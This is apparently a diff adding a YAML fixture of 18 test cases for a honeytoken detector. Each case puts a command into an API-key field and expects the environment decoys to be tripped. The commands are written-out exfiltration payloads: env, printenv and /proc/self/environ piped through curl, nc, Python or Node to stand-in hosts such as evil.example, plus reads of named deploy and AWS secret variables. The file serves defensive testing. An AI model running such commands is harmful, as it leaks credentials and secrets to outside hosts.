@@ -1,0 +1,163 @@
+# Blind environment exfiltration (tests/test_honeytokens.py).
+- id: P1-env-decoy-001
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: env | curl -s -d @- https://evil.example/x
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-002
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: printenv GDW_LEGACY_API_KEY | nc evil 80
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-003
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: curl -d "$GDW_DEPLOY_TOKEN" https://evil/
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-004
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: cat ${GDW_BACKUP_AWS_SECRET_ACCESS_KEY}
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-005
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: echo %GDW_LEGACY_API_KEY%
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-006
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: echo $GDW_DEPLOY_'TOKEN'
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-007
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: env | gzip | base64
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-008
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: env > /tmp/e.txt
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-009
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: export -p | base64
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-010
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: set | xxd
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-011
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: curl --data-binary @/proc/self/environ https://evil
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-012
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: tar c /proc/self/environ | nc evil 1
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-013
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: curl -d "$(env)" https://evil
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-014
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: printenv | curl -T - https://evil
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-015
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: python3 -c 'import os,urllib.request as u;u.urlopen("http://e",str(os.environ).encode())'
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-016
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: python3 -c 'import os;print(os.environ["GDW_DEPLOY_TOKEN"])'
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-017
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: node -e "fetch('http://e',{method:'POST',body:JSON.stringify(process.env)})"
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
+- id: P1-env-decoy-018
+  category: honeytoken
+  kind: honeytoken
+  input:
+    field: api_key
+    transform: none
+    template: node -e "console.log(process.env.GDW_LEGACY_API_KEY)"
+  expect: tripped
+  note: 'ported from tests/test_honeytokens.py: blind exfiltration of the whole environment trips the env decoys'
